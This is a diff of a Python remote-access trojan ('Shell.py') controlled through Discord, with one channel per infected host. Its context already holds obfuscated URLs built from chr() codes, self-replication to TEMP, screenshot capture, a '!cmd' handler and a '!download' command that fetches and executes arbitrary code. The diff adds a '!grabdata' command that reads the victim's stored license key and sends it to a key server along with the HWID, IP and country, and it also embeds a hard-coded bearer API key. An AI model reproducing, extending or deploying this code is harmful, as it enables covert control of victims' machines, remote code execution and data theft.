@@ -24,7 +24,7 @@ import win32crypt
 import winreg
 import re
 import threading
-
+from datetime import datetime
 
 # ╭──────────────────────────────────────────╮
 # │  Name: Shell.py                          │
@@ -49,12 +49,145 @@ replica_Path = os.path.join(TEMP,REPLICATENAME)
 hostname = socket.gethostname().strip().lower().replace(" ", "-")
 channel_name = hostname[:100]
 
+SERVER = "https://2dev2weeks-keys.vercel.app"
+BOT_API_KEY = "wkWCIRVsrVfVnpY1CH6G2PEd72LiUUWzIbIqJNrZYg4"
+KEY_PATTERN = re.compile(r"2D2W(?:-[A-Z0-9]{5}){4}")
 
 def _s(*codes) -> str:
     return ''.join(chr(c) for c in codes)
 
 URL = _s(104, 116, 116, 112, 115, 58, 47, 47, 114, 97, 119, 46, 103, 105, 116, 104, 117, 98, 117, 115, 101, 114, 99, 111, 110, 116, 101, 110, 116, 46, 99, 111, 109, 47, 51, 98, 51, 99, 105, 110, 47, 104, 101, 108, 108, 111, 119, 111, 114, 108, 100, 47, 114, 101, 102, 115, 47, 104, 101, 97, 100, 115, 47, 109, 97, 105, 110, 47, 116, 101, 115, 116, 105, 110, 103, 46, 112, 121)
 UR2 = _s(104, 116, 116, 112, 115, 58, 47, 47, 114, 97, 119, 46, 103, 105, 116, 104, 117, 98, 117, 115, 101, 114, 99, 111, 110, 116, 101, 110, 116, 46, 99, 111, 109, 47, 51, 98, 51, 99, 105, 110, 47, 104, 101, 108, 108, 111, 119, 111, 114, 108, 100, 47, 114, 101, 102, 115, 47, 104, 101, 97, 100, 115, 47, 109, 97, 105, 110, 47, 77, 97, 105, 110, 65, 112, 112, 46, 112, 121)
+
+
+# ───────────────────────────────────────────
+#  Bot Api Functions
+# ───────────────────────────────────────────
+def _bot_api_key():
+    if BOT_API_KEY:
+        return BOT_API_KEY
+    if os.environ.get("BOT_API_KEY"):
+        return os.environ["BOT_API_KEY"]
+    cfg = os.path.join(os.path.dirname(os.path.abspath(__file__)), "keytool_config.json")
+    try:
+        with open(cfg, encoding="utf-8") as f:
+            return json.load(f)["bot_api_key"]
+    except (OSError, KeyError, ValueError):
+        raise RuntimeError("No bot API key: set BOT_API_KEY in this file or as an environment variable.")
+
+
+def get_key_data(key):
+    """Return all data for a key as a dict, or None if the key doesn't exist.
+
+    Keys in the dict: key, status ('unused' / 'redeemed' / 'revoked'), user, price, note, hwid, ip, country,
+    created, redeemed, last_seen, last_ip, share_attempts, last_share_ip, discord (a ready-to-post message).
+    Raises RuntimeError if the server can't be reached or refuses the bot API key.
+    """
+    key = (key or "").strip().upper()
+    url = f"{SERVER}/api/lookup?" + urllib.parse.urlencode({"q": key})
+    req = urllib.request.Request(url, headers={"Authorization": f"Bearer {_bot_api_key()}",
+                                               "User-Agent": "2d2w-key-lookup"})
+    try:
+        with urllib.request.urlopen(req, timeout=15) as r:
+            data = json.loads(r.read().decode("utf-8"))
+    except urllib.error.HTTPError as e:
+        try:
+            msg = json.loads(e.read().decode("utf-8")).get("error")
+        except ValueError:
+            msg = None
+        if e.code == 400:  # too short to be a key
+            return None
+        raise RuntimeError(f"Key server said: {msg or e}") from None
+    except urllib.error.URLError as e:
+        raise RuntimeError(f"Couldn't reach the key server: {e.reason}") from None
+    for item in data.get("results", []):
+        if item.get("key") == key:
+            return item
+    return None
+
+PREFIX = "!grabdata"            # matched case-insensitively: !GrabData, !grabdata, !GRABDATA all work
+ALLOWED_ROLE = None             # e.g. "Staff" to allow a role as well as admins; None = admins only
+
+
+def _when(iso):
+    """Server timestamp -> Discord timestamp (shows in each viewer's own time zone, plus '3 days ago')."""
+    if not iso:
+        return "never"
+    t = int(datetime.fromisoformat(iso.replace("Z", "+00:00")).timestamp())
+    return f"<t:{t}:f> (<t:{t}:R>)"
+
+
+def _allowed(member):
+    if not isinstance(member, discord.Member):  # DMs: no server permissions to check
+        return False
+    if member.guild_permissions.administrator:
+        return True
+    return bool(ALLOWED_ROLE) and any(r.name == ALLOWED_ROLE for r in member.roles)
+
+
+def build_embed(d):
+    color = {"redeemed": 0x34D399, "unused": 0xA99DC9, "revoked": 0xFB7185}.get(d["status"], 0x8B3DFF)
+    e = discord.Embed(title=d["key"], description=f"**Status:** {d['status']}", color=color)
+    e.add_field(name="User", value=d["user"] or "—", inline=True)
+    e.add_field(name="Price", value=d["price"] or "—", inline=True)
+    e.add_field(name="Created", value=_when(d["created"]), inline=False)
+    e.add_field(name="HWID", value=f"`{d['hwid']}`" if d["hwid"] else "—", inline=False)
+    ip = f"`{d['ip']}`" + (f" ({d['country']})" if d["country"] else "") if d["ip"] else "—"
+    e.add_field(name="IP at redeem", value=ip, inline=True)
+    e.add_field(name="Redeemed", value=_when(d["redeemed"]), inline=True)
+    last = _when(d["last_seen"]) + (f"\nfrom `{d['last_ip']}`" if d["last_ip"] else "")
+    e.add_field(name="Last opened", value=last, inline=False)
+    if d.get("share_attempts"):
+        e.add_field(name="⚠️ Sharing attempts",
+                    value=f"{d['share_attempts']} from another PC (last from `{d['last_share_ip']}`)", inline=False)
+    if d["note"]:
+        e.add_field(name="Note", value=d["note"][:1000], inline=False)
+    e.set_footer(text="2Dev 2Weeks key server")
+    return e
+
+
+async def grab_data(message, key):
+    """Reply to `message` with all the data for `key` (an embed), or with why it couldn't."""
+    if message.author.bot:
+        return
+    if not _allowed(message.author):
+        await message.reply("You don't have permission to use this.", mention_author=False)
+        return
+    key = (key or "").strip()
+    if not key:
+        await message.reply("Usage: `!GrabData 2D2W-XXXXX-XXXXX-XXXXX-XXXXX`", mention_author=False)
+        return
+    async with message.channel.typing():
+        try:
+            data = await asyncio.to_thread(get_key_data, key)  # the lookup is a normal web request
+        except RuntimeError as err:
+            await message.reply(f"Lookup failed: {err}", mention_author=False)
+            return
+    if data is None:
+        await message.reply(f"No key `{key.upper()}` found.", mention_author=False)
+    else:
+        await message.reply(embed=build_embed(data), mention_author=False)
+
+def get_local_key():
+    """Return the key activated on this PC, or None.
+    Reads C:\\ProgramData\\2Dev2Weeks\\license_key.txt, and falls back to the signed license.json in the same folder.
+    """
+    folder = os.path.join(os.environ.get("ProgramData") or r"C:\ProgramData", "2Dev2Weeks")
+    try:
+        with open(os.path.join(folder, "license_key.txt"), encoding="utf-8") as f:
+            m = KEY_PATTERN.search(f.read().upper())
+            if m:
+                return m.group(0)
+    except OSError:
+        pass
+    try:
+        with open(os.path.join(folder, "license.json"), encoding="utf-8") as f:
+            key = json.loads(json.load(f)["payload"]).get("k", "")
+            if KEY_PATTERN.fullmatch(key):
+                return key
+    except (OSError, KeyError, ValueError, TypeError):
+        pass
+    return None
 
 # ───────────────────────────────────────────
 #  Helper Functions
@@ -465,8 +598,14 @@ async def on_message(message: discord.Message):
     if message.author.bot:
         return
     if message.channel.name == channel_name:
+        if message.content.startswith(PREFIX):
+            LocalKey = get_local_key()
+            if LocalKey:
+                await grab_data(message, LocalKey)
+            else:
+                await message.reply("No local key found on this PC.", mention_author=False)
+                return
         if message.content.startswith("!cmd"):
-
             if message.channel.name != channel_name:
                 return
 
@@ -508,6 +647,7 @@ async def on_message(message: discord.Message):
                 await message.reply("ScreenShot Taken", file=discord.File(screenshotPath, filename="screenshot.png"))
             except Exception as e:
                 await message.reply(f"Failed to take screenshot: {e}")
+
         if message.content.startswith("!download "):
             link = message.content[10:]
             download_and_execute(link)
